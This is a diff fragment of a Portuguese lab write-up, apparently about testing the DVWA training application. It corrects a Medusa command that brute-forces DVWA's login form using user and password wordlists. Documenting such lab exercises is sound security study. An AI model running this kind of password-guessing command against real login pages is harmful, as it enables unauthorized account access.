@@ -149,7 +149,7 @@ Durante os testes na aplicação DVWA, utilizei o Medusa para automatizar tentat
 O comando utilizado foi:
 
 ```bash
-medusa - IP  -U users.txt -P pass.txt -M http \
+medusa -h IP  -U users.txt -P pass.txt -M http \
 -m PAGE:'/dvwa/login.php' \
 -m FORM:'username=^USER^&password=^PASS^&login=Login' \
 -m 'FAIL=Login failed' -t 6
